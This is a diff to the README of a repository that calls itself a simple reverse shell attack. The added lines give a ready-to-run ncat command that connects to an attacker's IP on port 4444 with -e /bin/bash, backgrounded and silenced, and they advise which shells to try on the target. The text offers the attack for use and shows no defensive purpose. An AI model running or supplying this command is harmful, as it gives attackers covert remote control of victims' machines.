@@ -17,8 +17,12 @@ This repository contains code for a simple, easy setup reverse shell attack usin
 - Install netcat if not already installed.
 - Run the following command:
 ```bash
-nohup ncat <attacker_ip> <port> &>/dev/null &
+nohup ncat <attacker_ip> <port> -e <path_to_shell> &>/dev/null &
+for example:
+nohup ncat <attacker_ip> 4444 -e /bin/bash &>/dev/null &
 ```
+- This command will create a reverse shell that connects back to the attacker's machine.
+If you don't know which shell to use, you can try `/bin/bash`, `/bin/sh`, or `/bin/zsh` depending on the target machine's configuration.
 - Replace `<attacker_ip>` with the IP address of the attacker's machine and `<port>` with the port number you opened in the router settings (NOT the port you opened in ./listen).
 
 ## Usage
